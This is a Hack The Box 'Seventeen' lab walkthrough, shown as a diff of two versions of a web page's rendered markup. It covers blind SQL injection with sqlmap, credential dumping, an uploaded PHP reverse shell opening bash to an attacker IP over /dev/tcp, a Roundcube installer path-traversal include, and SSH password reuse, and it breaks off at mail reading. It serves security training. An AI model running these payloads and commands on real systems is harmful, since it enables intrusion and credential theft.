",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lc",null,{"items":["$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:0","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:1","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:2","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:3","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:4","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:props:children:4:props:items:5"],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$La",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Seventeen Walkthrough"}],["$","p",null,{"className":"article-dek","children":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots reached Kavi, whose sudoed npm startup script installed a malicious package from an attacker-controlled registry as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Seventeen"}],["$","small",null,{"children":"Linux · Hard"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:29:34.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/seventeen","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-seventeen-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Seventeen machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],"$L2b"]}]]}],"$L2c","$L2d"]}],"$L2e"]}],"$L2f","$L30"]
+21:[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","aria-current":"$undefined","children":"Projects"}],["$","$Ld","/research",{"href":"/research","aria-current":"$undefined","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","aria-current":"$undefined","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","aria-current":"$undefined","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":["$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:0","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:1","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:2","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:3","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:4","$0:t:t:d:r:props:children:1:props:children:1:props:children:5:props:children:props:notFound:0:0:props:children:0:props:children:4:props:items:5"],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Seventeen Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots reached Kavi, whose sudoed npm startup script installed a malicious package from an attacker-controlled registry as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Seventeen"}],["$","small",null,{"children":["Linux"," · ","Hard"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T11:29:34.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/seventeen","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]],null,null]}]]}],"$L2b"]}],"$L2c","$L2d"]}],"$L2e"]}],"$L2f","$L30"]
 31:"ArticleReadingGuide"
-32:I[8945,["500","$8","851","$9"],"$31"]
-2b:["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Seventeen machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/seventeen","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]
+32:I[8725,["756","$2","851","$3"],"$31"]
+:HL["/writing/covers/hackthebox-seventeen-walkthrough.webp","image",{"fetchPriority":"high"}]
+2b:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-seventeen-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Seventeen machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Seventeen machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/seventeen","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
 2c:["$","div",null,{"className":"article-rule"}]
-33:T70e6,<blockquote>
+33:T8238,<blockquote>
 <p><strong>Difficulty:</strong> Hard<br><strong>OS:</strong> Linux<br><strong>Techniques:</strong> VHost Fuzzing, Boolean-Based Blind SQLi, File Upload, LFI Chaining, Docker Breakout, Password Reuse, Malicious NPM Package, Privilege Escalation<br><strong>Flags:</strong></p>
 <ul>
 <li>User: <code>5c697a[redacted]d4a6755bc9</code></li>
@@ -71,17 +75,17 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <hr>
 <h2 id="phase-1-reconnaissance-and-discovery">Phase 1: Reconnaissance &amp; Discovery</h2>
 <h3 id="step-1-1-nmap-scan-know-your-attack-surface">Step 1.1: Nmap Scan: Know Your Attack Surface</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">sudo nmap -p- --min-rate 10000 -oN nmap_alltcp.txt 10.129.227.143
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo nmap -p- --min-rate 10000 -oN nmap_alltcp.txt 10.129.227.143
 </code></pre>
 <p><strong>Why this command?</strong></p>
 <ul>
-<li><code>-p-</code>: Scan all 65,535 ports. Hard boxes often hide services on non-standard ports.</li>
-<li><code>--min-rate 10000</code>: Flood the target with packets to speed up the scan. HTB machines can handle it.</li>
-<li><code>-oN</code>: Save output. You <em>will</em> forget port numbers.</li>
+<li><code class="article-code-short">-p-</code>: Scan all 65,535 ports. Hard boxes often hide services on non-standard ports.</li>
+<li><code><span class="whole-word">--min</span>-rate 10000</code>: Flood the target with packets to speed up the scan. HTB machines can handle it.</li>
+<li><code class="article-code-short">-oN</code>: Save output. You <em>will</em> forget port numbers.</li>
 </ul>
 
 <p><strong>Results:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>PORT     STATE SERVICE
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>PORT     STATE SERVICE
 22/tcp   open  ssh
 80/tcp   open  http
 8000/tcp open  http-alt
@@ -89,41 +93,41 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <p><strong>Analysis:</strong></p>
 <ul>
 <li><strong>Port 22 (SSH):</strong> Usually the final destination, not the entry point. We note it but don't brute-force yet.</li>
-<li><strong>Port 80 (HTTP):</strong> The main web server. our first target.</li>
+<li><strong>Port 80 (HTTP):</strong> The main web server. Always our first target.</li>
 <li><strong>Port 8000 (HTTP-ALT):</strong> Another web server! This is suspicious. It might be a different application, a development instance, or a container endpoint.</li>
 </ul>
 <p><strong>Baby Step:</strong> When you see multiple HTTP ports, treat them as completely separate applications. Don't assume they're the same site.</p>
 <hr>
 <h3 id="step-1-2-add-domains-to-etc-hosts">Step 1.2: Add Domains to <code>/etc/hosts</code></h3>
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">sudo bash -c 'echo "10.129.227.143 seventeen.htb exam.seventeen.htb oldmanagement.seventeen.htb mastermailer.seventeen.htb" &gt;&gt; /etc/hosts'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo bash -c 'echo "10.129.227.143 seventeen.htb exam.seventeen.htb oldmanagement.seventeen.htb mastermailer.seventeen.htb" &gt;&gt; /etc/hosts'
 </code></pre>
-<p><strong>Why?</strong> Modern web servers use <strong>Virtual Hosts (VHosts)</strong> to serve different content based on the <code>Host</code> header. Accessing <code>http://10.129.227.143</code> might return a default page, but <code>http://seventeen.htb</code> might return the actual application.</p>
+<p><strong>Why?</strong> Modern web servers use <strong>Virtual Hosts (VHosts)</strong> to serve different content based on the <code class="article-code-short">Host</code> header. Accessing <code>http://10.129.227.143</code> might return a default page, but <code>http://seventeen.htb</code> might return the actual application.</p>
 
 <hr>
 <h3 id="step-1-3-vhost-fuzzing-finding-hidden-subdomains">Step 1.3: VHost Fuzzing: Finding Hidden Subdomains</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 4"><code class="language-bash" data-language="bash">ffuf -c -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 4"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ffuf -c -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
      -u http://seventeen.htb -H "Host: FUZZ.seventeen.htb" -fw 2760
 </code></pre>
 <p><strong>Why this tool/command?</strong></p>
 <ul>
-<li><code>ffuf</code> is a fast web fuzzer.</li>
-<li><code>-H "Host: FUZZ.seventeen.htb"</code>: We fuzz the <code>Host</code> header. The server might route <code>exam.seventeen.htb</code> to a completely different application.</li>
-<li><code>-fw 2760</code>: Filter out responses with 2760 words (the default page size). We're looking for anomalies.</li>
+<li><code class="article-code-short">ffuf</code> is a fast web fuzzer.</li>
+<li><code><span class="whole-word">-H</span> "Host: FUZZ.seventeen.htb"</code>: We fuzz the <code class="article-code-short">Host</code> header. The server might route <code>exam.seventeen.htb</code> to a completely different application.</li>
+<li><code class="article-code-short">-fw 2760</code>: Filter out responses with 2760 words (the default page size). We're looking for anomalies.</li>
 </ul>
 
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 5"><code>exam                    [Status: 200, Size: 17375, Words: 3222, Lines: 348, Duration: 18ms]
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 5"><span class="article-code-toolbar" data-language="text"></span><code>exam                    [Status: 200, Size: 17375, Words: 3222, Lines: 348, Duration: 18ms]
 </code></pre>
 <p><strong>Analysis:</strong> We found <code>exam.seventeen.htb</code>! This is a completely different application living on the same IP address.</p>
 <hr>
 <h2 id="phase-2-exam-management-system-sql-injection">Phase 2: Exam Management System: SQL Injection</h2>
 <h3 id="step-2-1-recon-the-exam-site">Step 2.1: Recon the Exam Site</h3>
 <p>Browse to <code>http://exam.seventeen.htb</code>. We see an "Exam Management System." There's a "Take Exam" link that goes to:</p>
-<pre tabindex="0" aria-label="Code or terminal block 6"><code>http://exam.seventeen.htb/?p=take_exam&amp;id=1
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 6"><span class="article-code-toolbar" data-language="text"></span><code>http://exam.seventeen.htb/?p=take_exam&amp;id=1
 </code></pre>
 <p><strong>Why is this interesting?</strong></p>
 <ul>
-<li><code>?p=take_exam&amp;id=1</code>: The <code>id</code> parameter looks like a database query. This suggests <strong>SQL injection</strong>.</li>
+<li><code>?p=take_exam&amp;id=1</code>: The <code class="article-code-short">id</code> parameter looks like a database query. This suggests <strong>SQL injection</strong>.</li>
 <li>The application is PHP (confirmed by <code>X-Powered-By: PHP/7.2.34</code> header).</li>
 </ul>
 
@@ -131,20 +135,20 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <h3 id="step-2-2-confirming-the-vulnerability">Step 2.2: Confirming the Vulnerability</h3>
 <p>We could manually test with <code>' AND 1=1 --</code> vs <code>' AND 1=2 --</code>, but this is a <strong>boolean-based blind SQL injection</strong> - the page changes slightly based on whether the SQL condition is true or false. Manual testing is tedious.</p>
 <p><strong>Enter sqlmap:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 7"><code class="language-bash" data-language="bash">sqlmap --url 'http://exam.seventeen.htb/?p=take_exam&amp;id=1' \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 7"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sqlmap --url 'http://exam.seventeen.htb/?p=take_exam&amp;id=1' \
        -p id --technique B --dbs --batch --threads 10
 </code></pre>
 <p><strong>Why these flags?</strong></p>
 <ul>
-<li><code>-p id</code>: Target the <code>id</code> parameter.</li>
-<li><code>--technique B</code>: Boolean-based blind. We know it's not error-based or time-based because the page content changes.</li>
-<li><code>--dbs</code>: List all databases.</li>
-<li><code>--batch</code>: Auto-answer prompts.</li>
-<li><code>--threads 10</code>: Boolean-based is safe to parallelize.</li>
+<li><code class="article-code-short">-p id</code>: Target the <code class="article-code-short">id</code> parameter.</li>
+<li><code><span class="whole-word">--techni</span>que B</code>: Boolean-based blind. We know it's not error-based or time-based because the page content changes.</li>
+<li><code class="article-code-short">--dbs</code>: List all databases.</li>
+<li><code class="article-code-short">--batch</code>: Auto-answer prompts.</li>
+<li><code><span class="whole-word">--thread</span>s 10</code>: Boolean-based is safe to parallelize.</li>
 </ul>
 
 <p><strong>Results:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 8"><code>available databases [4]:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 8"><span class="article-code-toolbar" data-language="text"></span><code>available databases [4]:
 [*] db_sfms
 [*] erms_db
 [*] information_schema
@@ -152,22 +156,22 @@ f:["$","span",null,{"children":"CyberKareem"}]
 </code></pre>
 <p><strong>Analysis:</strong></p>
 <ul>
-<li><code>erms_db</code>: Likely the Exam Reviewer Management System database.</li>
-<li><code>db_sfms</code>: Unknown - "School File Management System"?</li>
+<li><code class="article-code-short">erms_db</code>: Likely the Exam Reviewer Management System database.</li>
+<li><code class="article-code-short">db_sfms</code>: Unknown - "School File Management System"?</li>
 <li><code>roundcubedb</code>: <strong>Roundcube</strong> is a webmail application. We haven't seen it yet, but the database confirms it exists somewhere.</li>
 </ul>
 <hr>
 <h3 id="step-2-3-extracting-credentials">Step 2.3: Extracting Credentials</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 9"><code class="language-bash" data-language="bash">sqlmap --url 'http://exam.seventeen.htb/?p=take_exam&amp;id=1' -p id --technique B \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 9"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sqlmap --url 'http://exam.seventeen.htb/?p=take_exam&amp;id=1' -p id --technique B \
        -D db_sfms -T student --dump --batch --threads 10
 </code></pre>
 <p><strong>Why <code>db_sfms.student</code>?</strong></p>
 <ul>
-<li>We need credentials. The <code>student</code> table sounds like it has login info.</li>
+<li>We need credentials. The <code class="article-code-short">student</code> table sounds like it has login info.</li>
 <li>We're hunting for passwords we can actually crack or use.</li>
 </ul>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 10"><code>| stud_id | yr | gender | stud_no | lastname | password                           | firstname |
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 10"><span class="article-code-toolbar" data-language="text"></span><code>| stud_id | yr | gender | stud_no | lastname | password                           | firstname |
 |---------|----|--------|---------|----------|------------------------------------|-----------|
 | 3       | 2C | Female | 31234   | Shane    | REDACTED_HASH_OR_FLAG   | Kelly     |
 </code></pre>
@@ -176,7 +180,7 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <hr>
 <h3 id="step-2-4-the-avatar-path-leak">Step 2.4: The Avatar Path Leak</h3>
 <p>While dumping <code>erms_db.users</code>, we notice:</p>
-<pre tabindex="0" aria-label="Code or terminal block 11"><code>| avatar                    |
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 11"><span class="article-code-toolbar" data-language="text"></span><code>| avatar                    |
 |---------------------------|
 | ../oldmanagement/files/avatar.png |
 </code></pre>
@@ -195,8 +199,8 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <p><strong>Why port 8000?</strong> The application redirects to <code>:8000/oldmanagement/</code>, confirming the service on port 8000 hosts this application.</p>
 <p><strong>Login with Kelly's credentials:</strong></p>
 <ul>
-<li><strong>Student ID:</strong> <code>31234</code></li>
-<li><strong>Password:</strong> <code>REDACTED</code></li>
+<li><strong>Student ID:</strong> <code class="article-code-short">31234</code></li>
+<li><strong>Password:</strong> <code class="article-code-short">REDACTED</code></li>
 </ul>
 
 <hr>
@@ -204,7 +208,7 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <p>After logging in, we see a file list with a PDF: <code>Marksheet-finals.pdf</code>. We download and read it.</p>
 <p>At the end of the PDF:</p>
 <blockquote>
-<p>"...You can use our new webmail service instead. (<span class="article-lab-address">https://mastermailer.seventeen.htb/<span> (lab-only address)</span></span>)"</p>
+<p>"...You can use our new webmail service instead. (<span class="article-lab-address">https://mastermailer.seventeen.htb/</span>)"</p>
 </blockquote>
 <p><strong>Why is this critical?</strong></p>
 <ul>
@@ -216,14 +220,14 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <hr>
 <h3 id="step-3-3-uploading-the-webshell">Step 3.3: Uploading the Webshell</h3>
 <p>The file manager allows uploads. We create a PHP reverse shell:</p>
-<pre tabindex="0" aria-label="php code or terminal block 12"><code class="language-php" data-language="php">&lt;?php system("bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1'"); ?&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 12"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">&lt;?php system("bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/443 0&gt;&amp;1'"); ?&gt;
 </code></pre>
 <p>We name it <code>papers.php</code> and upload it.</p>
 <p><strong>Why <code>papers.php</code>?</strong></p>
 <ul>
 <li>The Roundcube exploit we'll use later (CVE-2020-12640) requires a file and a directory with the same name.</li>
-<li>We discovered a <code>papers</code> directory exists at <code>files/31234/papers/</code> via feroxbuster.</li>
-<li>By uploading <code>papers.php</code> alongside the <code>papers/</code> directory, we satisfy the LFI condition.</li>
+<li>We discovered a <code class="article-code-short">papers</code> directory exists at <code>files/31234/papers/</code> via feroxbuster.</li>
+<li>By uploading <code>papers.php</code> alongside the <code class="article-code-short">papers/</code> directory, we satisfy the LFI condition.</li>
 </ul>
 
 <hr>
@@ -245,10 +249,10 @@ f:["$","span",null,{"children":"CyberKareem"}]
 <li>Roundcube's installer saves plugin names to <code>config/config.inc.php</code>.</li>
 <li>When any Roundcube page loads, it <code>include()</code>s plugins from <code>plugins/[plugin_name]/[plugin_name].php</code>.</li>
 <li>By submitting a plugin name with path traversal (<code>../../../../../../../../../var/www/html/oldmanagement/files/31234/papers</code>), Roundcube traverses out of its webroot and into our uploaded file.</li>
-<li>Because <code>papers/</code> (directory) and <code>papers.php</code> (file) both exist, the include resolves to our shell.</li>
+<li>Because <code class="article-code-short">papers/</code> (directory) and <code>papers.php</code> (file) both exist, the include resolves to our shell.</li>
 </ol>
 <p><strong>The exploit request:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">curl -c /tmp/mailcookie.txt -s -o /dev/null \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -c /tmp/mailcookie.txt -s -o /dev/null \
   'http://mastermailer.seventeen.htb:8000/mastermailer/installer/index.php?_step=2'
 
 curl -b /tmp/mailcookie.txt -X POST \
@@ -258,44 +262,44 @@ curl -b /tmp/mailcookie.txt -X POST \
   -d '_step=2&amp;_product_name=Seventeen+Webmail&amp;_plugins_qwerty=../../../../../../../../../var/www/html/oldmanagement/files/31234/papers&amp;submit=UPDATE+CONFIG'
 </code></pre>
 <p>Then trigger the include:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash">curl -b /tmp/mailcookie.txt \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -b /tmp/mailcookie.txt \
   'http://mastermailer.seventeen.htb:8000/mastermailer/'
 </code></pre>
 
 <hr>
 <h3 id="step-4-3-catching-the-shell">Step 4.3: Catching the Shell</h3>
 <p>In a listener on Kali:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">nc -lnvp 443
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lnvp 443
 </code></pre>
 <p>When Roundcube loads and includes our shell, we get:</p>
-<pre tabindex="0" aria-label="Code or terminal block 16"><code>www-data@f7f52ebdcf22:/var/www/html/oldmanagement/files/31234$
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 16"><span class="article-code-toolbar" data-language="text"></span><code>www-data@f7f52ebdcf22:/var/www/html/oldmanagement/files/31234$
 </code></pre>
 <p><strong>Analysis:</strong> The hostname (<code>f7f52ebdcf22</code>) is a Docker container ID. We're in a container.</p>
 <hr>
 <h2 id="phase-5-docker-breakout-to-mark">Phase 5: Docker Breakout to Mark</h2>
 <h3 id="step-5-1-container-enumeration">Step 5.1: Container Enumeration</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash">id          # uid=33(www-data)
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">id          # uid=33(www-data)
 hostname    # f7f52ebdcf22 (Docker container)
 cat /etc/passwd | grep -v -e nologin -e false
 </code></pre>
 <p><strong>Why check <code>/etc/passwd</code>?</strong> We need to know what users exist in the container AND on the host. SSH keys or passwords found here might work on the host.</p>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>root:x:0:0:root:/root:/bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>root:x:0:0:root:/root:/bin/bash
 mark:x:1000:1000:,,,:/var/www/html:/bin/bash
 </code></pre>
-<p><strong>Analysis:</strong> <code>mark</code> is a real user with a shell. This is our target.</p>
+<p><strong>Analysis:</strong> <code class="article-code-short">mark</code> is a real user with a shell. This is our target.</p>
 <hr>
 <h3 id="step-5-2-hunting-for-credentials">Step 5.2: Hunting for Credentials</h3>
 <p>The container hosts three web applications:</p>
-<pre tabindex="0" aria-label="Code or terminal block 19"><code>/var/www/html/employeemanagementsystem
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 19"><span class="article-code-toolbar" data-language="text"></span><code>/var/www/html/employeemanagementsystem
 /var/www/html/mastermailer
 /var/www/html/oldmanagement
 </code></pre>
 <p>We check database connection files:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 20"><code class="language-bash" data-language="bash">cat /var/www/html/employeemanagementsystem/process/dbh.php
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 20"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /var/www/html/employeemanagementsystem/process/dbh.php
 </code></pre>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="php code or terminal block 21"><code class="language-php" data-language="php">$servername = "localhost";
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 21"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">$servername = "localhost";
 $dBUsername = "root";
 $dbPassword = "REDACTED";
 $dBName = "ems";
@@ -304,29 +308,29 @@ $dBName = "ems";
 <hr>
 <h3 id="step-5-3-ssh-as-mark">Step 5.3: SSH as Mark</h3>
 <p>We try the database password as Mark's SSH password:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">ssh -o StrictHostKeyChecking=no mark@seventeen.htb
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh -o StrictHostKeyChecking=no mark@seventeen.htb
 # Password: REDACTED
 </code></pre>
 <p><strong>Why does this work?</strong> Password reuse is rampant. The same person who set the database password probably set the user password.</p>
 <p><strong>Grab the user flag:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">cat ~/user.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat ~/user.txt
 # 5c697[redacted]2d4a755bc9
 </code></pre>
 <hr>
 <h2 id="phase-6-from-mark-to-kavi">Phase 6: From Mark to Kavi</h2>
 <h3 id="step-6-1-reading-kavi-s-mail">Step 6.1: Reading Kavi's Mail</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 24"><code class="language-bash" data-language="bash">cat /var/mail/kavi
